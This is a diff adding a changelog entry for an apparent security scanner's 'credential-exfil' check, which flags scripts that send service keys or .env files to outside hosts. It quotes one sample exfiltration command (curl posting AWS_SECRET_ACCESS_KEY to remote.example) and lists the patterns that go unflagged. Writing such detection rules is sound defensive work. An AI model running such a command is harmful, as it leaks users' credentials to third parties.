@@ -14,6 +14,16 @@ into the GitHub release notes when you publish, then move them under that versio
 
 ## Unreleased
 
+- **Credential exfiltration: a named key or a `.env` file sent to someone else's host (#385).** The
+  skill `credential-exfil` check now also reports, at `high`, a bundled script command that sends a
+  listed service's credential by name (`curl -d "$AWS_SECRET_ACCESS_KEY" https://remote.example`)
+  to a literal remote host outside that service's domains, or sends a `.env` file (or `.env.*`) to
+  a literal remote host. The services and their domains are a small table,
+  `packages/core/src/data/credential-vendor-domains.json` (AWS, Google Cloud, Azure, GitHub, OpenAI,
+  Anthropic, Stripe, Slack, Hugging Face). A key sent to its own service, an unlisted key name, a
+  variable or built URL, a loopback or private host, and `.env.example`, `.env.sample` and
+  `.env.template` stay quiet.
+
 ## 0.5.2
 
 A second precision release. Checks now judge an instruction file by everything its agent loads with
